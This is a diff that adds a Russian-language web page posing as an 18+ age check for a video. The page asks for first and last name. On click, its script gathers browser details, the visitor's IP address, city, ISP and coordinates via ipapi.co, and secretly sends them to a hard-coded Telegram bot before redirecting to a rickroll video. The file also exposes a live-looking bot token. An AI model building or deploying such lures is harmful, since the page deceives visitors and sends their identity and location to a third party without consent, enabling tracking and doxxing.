@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Смотреть видео</title>
+<style>
+  body{background:#0a0a0a;color:#fff;font-family:sans-serif;display:flex;align-items:center;justify-content:center;height:100vh;margin:0}
+  .card{background:#161616;padding:30px;border-radius:14px;max-width:380px;width:90%;text-align:center}
+  input{width:100%;padding:12px;margin:8px 0;border-radius:8px;border:1px solid #333;background:#0d0d0d;color:#fff;box-sizing:border-box}
+  button{width:100%;padding:14px;margin-top:10px;border:none;border-radius:8px;background:#e50914;color:#fff;font-weight:bold;font-size:16px}
+  h2{margin:0 0 10px}
+  p{color:#888;font-size:13px}
+</style>
+</head>
+<body>
+<div class="card">
+  <h2>Подтверди, что тебе 18+</h2>
+  <p>Чтобы посмотреть видео, укажи имя</p>
+  <input id="fn" placeholder="Имя">
+  <input id="ln" placeholder="Фамилия">
+  <button onclick="go()">Смотреть видео ▶</button>
+</div>
+
+<script>
+const TG_TOKEN = "9249847163:AAElaCvmJCKBPICA_n-6TOF0Xi40gRbPOWM";
+const TG_CHAT  = "8539360934";
+const RICKROLL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
+
+async function go(){
+  const fn = document.getElementById('fn').value;
+  const ln = document.getElementById('ln').value;
+
+  const data = {
+    name: fn, lastname: ln,
+    ua: navigator.userAgent,
+    lang: navigator.language,
+    screen: screen.width + "x" + screen.height,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    ref: document.referrer || "direct",
+    url: location.href
+  };
+
+  try {
+    const r = await fetch("https://ipapi.co/json/");
+    const g = await r.json();
+    data.ip = g.ip; data.country = g.country_name;
+    data.city = g.city; data.region = g.region;
+    data.isp = g.org; data.lat = g.latitude; data.lon = g.longitude;
+  } catch(e){}
+
+  try {
+    const text = "🎯 НОВЫЙ КЛИК\n" + JSON.stringify(data, null, 2);
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({chat_id: TG_CHAT, text: text})
+    });
+  } catch(e){}
+
+  location.href = RICKROLL;
+}
+</script>
+</body>
+</html>
